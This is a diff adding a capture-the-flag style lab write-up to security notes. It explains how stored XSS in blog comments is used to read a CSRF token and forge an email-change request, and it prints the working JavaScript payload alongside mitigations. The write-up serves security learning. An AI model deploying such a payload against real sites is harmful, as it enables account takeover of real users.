@@ -539,3 +539,42 @@ Real-World Impact:
 
 · Session Hijacking: Stealing a session cookie allows an attacker to impersonate the victim without knowing their credentials, leading to complete Account Takeover (ATO).
 · Mitigation: Always set HttpOnly on session cookies to block JavaScript access, and enforce SameSite attributes.
+
+
+## 🧪 Lab 22: Exploiting XSS to bypass CSRF defenses
+
+**Concept:** 
+The application has a Stored XSS vulnerability in blog comments and a CSRF-protected email change endpoint (`/my-account/change-email`). Normally, CSRF tokens prevent cross-origin attacks because attackers cannot read responses due to Same-Origin Policy. However, because XSS executes in the same origin, the malicious script can fetch the `/my-account` page, extract the valid `csrf` token, and submit a forged state-changing request.
+
+**Methodology:**
+1. Confirmed Stored XSS in the comment field.
+2. Crafted a JavaScript payload that makes an XHR GET request to `/my-account`.
+3. Parsed the HTML response with regex to extract the CSRF token (`name="csrf" value="..."`).
+4. Sent a POST request to `/my-account/change-email` with the stolen token and an attacker-controlled email.
+5. Delivered the payload via comment; the victim bot executed it and the email was changed, solving the lab.
+
+**Payload Used:**
+```html
+<script>
+var req = new XMLHttpRequest();
+req.onload = handleResponse;
+req.open('get', '/my-account', true);
+req.send();
+function handleResponse() {
+    var token = this.responseText.match(/name="csrf" value="(\w+)"/)[1];
+    var changeReq = new XMLHttpRequest();
+    changeReq.open('post', '/my-account/change-email', true);
+    changeReq.send('csrf=' + token + '&email=test@test.com');
+};
+</script>
+
+Why CSRF fails against XSS:
+
+· CSRF tokens assume the attacker cannot read same-origin responses. XSS runs inside the origin, breaking that assumption.
+· The browser automatically attaches the victim's session cookie to the XHR request.
+
+Real-World Impact:
+
+· Account Takeover: Changing the victim's email allows the attacker to trigger password reset and take full control of the account.
+· CSRF Bypass in Bug Bounty: Chaining XSS with CSRF turns a medium/low issue into a Critical (P1) exploit.
+· Mitigation: Fix the XSS (output encoding, CSP), use SameSite cookies, and require password confirmation for sensitive actions.
